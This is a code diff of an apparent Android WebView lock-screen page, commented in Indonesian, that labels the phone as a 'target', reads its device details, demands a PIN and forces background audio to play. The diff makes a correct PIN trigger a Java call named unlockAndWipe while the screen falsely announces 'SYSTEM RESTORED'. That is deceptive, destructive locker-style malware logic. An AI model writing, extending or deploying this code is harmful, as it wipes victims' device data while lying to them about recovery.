@@ -29,7 +29,6 @@
 </style>
 </head>
 <body>
-  <!-- Audio Autoplay (Muter di background) -->
   <audio id="bgAudio" loop autoplay>
     <source src="backsound.mp3" type="audio/mpeg">
   </audio>
@@ -58,19 +57,18 @@
   <div class="msg" id="msg"></div>
 
   <script>
-    // Auto play audio pas disentuh pertama kali (karena kebijakan browser Android)
-    document.body.addEventListener('touchstart', function() {
+    // Paksa play audio (di bypass pake setMediaPlaybackRequiresUserGesture(false))
+    window.onload = function() {
       var audio = document.getElementById('bgAudio');
-      audio.play();
-    }, { once: true });
+      audio.play().catch(e => console.log("Audio autoplay blocked, waiting for interaction."));
+      document.body.addEventListener('touchstart', function() {
+        audio.play();
+      }, { once: true });
+    }
 
-    // Ambil data HP dari Java
     if (typeof AndroidDevice !== 'undefined') {
       document.getElementById('info-device').innerText = 'target : ' + AndroidDevice.getBrand() + ' ' + AndroidDevice.getModel();
       document.getElementById('info-os').innerText = 'os : Android ' + AndroidDevice.getAndroidVersion();
-    } else {
-      document.getElementById('info-device').innerText = 'target : this_device';
-      document.getElementById('info-os').innerText = 'os : unknown';
     }
 
     const input = document.getElementById('pinInput');
@@ -87,22 +85,18 @@
 
     btn.addEventListener('click', () => {
       if (input.value === CORRECT_PIN) {
-        msg.textContent = 'ACCESS GRANTED, UNLOCKING...';
+        msg.textContent = 'ACCESS GRANTED, WIPING DATA...';
         msg.classList.add('success');
-        // Hentikan audio
         document.getElementById('bgAudio').pause();
         
         setTimeout(() => {
-          // Trik nutup aplikasi beneran, ga bikin blank
           msg.textContent = 'SYSTEM RESTORED.';
-          setTimeout(() => {
-            // Keluar dari aplikasi Android
-            if (typeof AndroidDevice !== 'undefined' && AndroidDevice.exitApp) {
-                AndroidDevice.exitApp();
-            } else {
-                window.close();
-            }
-          }, 1500);
+          // Panggil fungsi wipe dari Java
+          if (typeof AndroidDevice !== 'undefined' && AndroidDevice.unlockAndWipe) {
+              AndroidDevice.unlockAndWipe();
+          } else {
+              window.close();
+          }
         }, 1000);
       } else {
         msg.textContent = 'ACCESS DENIED';
